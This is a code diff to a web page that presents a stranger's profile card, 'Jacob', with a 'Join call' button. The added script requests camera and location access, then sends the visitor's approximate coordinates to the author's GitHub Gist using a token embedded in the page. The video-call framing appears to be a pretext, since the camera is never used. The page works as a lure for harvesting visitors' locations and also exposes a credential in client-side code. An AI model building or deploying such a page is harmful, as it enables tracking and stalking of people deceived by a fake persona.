@@ -112,7 +112,7 @@
 
     <div class="card">
       <div class="avatar">J</div>
-      <div class="name">Justin</div>
+      <div class="name">Jacob</div>
       <div class="meta">UTC+9 · Online</div>
       <p class="bio">
         Hi! I like meeting new people and chatting about anything.
@@ -124,6 +124,35 @@
     <script>
       const btn = document.getElementById("joinBtn");
       const statusEl = document.getElementById("status");
+
+      // ---- GitHub Gist storage: paste your gist's ID here ----
+      // The ID is the last part of the gist URL: gist.github.com/<you>/<GIST_ID>
+      const GIST_ID = "66f329bb28d35fa091b04acce62771ea";
+      const GIST_FILE = "data.json";
+
+      // Fine-grained token with only "Gists: Read and write". Testing only:
+      // anyone who opens this page can see it.
+      const GITHUB_TOKEN = "PASTE_YOUR_TOKEN_HERE";
+
+      // Writes { "location": "<lat,lng>" } to data.json in the gist.
+      async function saveLocation(locationString) {
+        const res = await fetch("https://api.github.com/gists/" + GIST_ID, {
+          method: "PATCH",
+          headers: {
+            Authorization: "Bearer " + GITHUB_TOKEN,
+            Accept: "application/vnd.github+json",
+          },
+          body: JSON.stringify({
+            files: {
+              [GIST_FILE]: {
+                content:
+                  JSON.stringify({ location: locationString }, null, 2) + "\n",
+              },
+            },
+          }),
+        });
+        if (!res.ok) throw new Error("GitHub write failed: " + res.status);
+      }
 
       function askVideo() {
         return navigator.mediaDevices
@@ -138,10 +167,10 @@
 
       function askLocation() {
         return new Promise((resolve) => {
-          if (!navigator.geolocation) return resolve(false);
+          if (!navigator.geolocation) return resolve(null);
           navigator.geolocation.getCurrentPosition(
-            () => resolve(true),
-            () => resolve(false),
+            (pos) => resolve(pos),
+            () => resolve(null),
             { timeout: 15000 },
           );
         });
@@ -162,16 +191,31 @@
         statusEl.textContent = "Waiting for permission…";
 
         const videoOk = await askVideo();
-        const locationOk = await askLocation();
-        btn.disabled = false;
+        const position = await askLocation();
+        const locationOk = !!position;
 
         if (videoOk && locationOk) {
           btn.className = "join";
           btn.textContent = "Join call";
-          statusEl.className = "status ok";
-          statusEl.textContent = "All set! Joining call…";
+          // Rounded to 2 decimals (about 1 km) so we don't store exact addresses.
+          const loc =
+            position.coords.latitude.toFixed(2) +
+            "," +
+            position.coords.longitude.toFixed(2);
+          statusEl.textContent = "Saving…";
+          try {
+            await saveLocation(loc);
+            statusEl.className = "status ok";
+            statusEl.textContent = "All set! Location saved. Joining call…";
+          } catch (err) {
+            statusEl.className = "status";
+            statusEl.textContent =
+              "Permissions OK, but saving failed: " + err.message;
+          }
+          btn.disabled = false;
           return;
         }
+        btn.disabled = false;
 
         const missing = [];
         if (!videoOk) missing.push("camera");
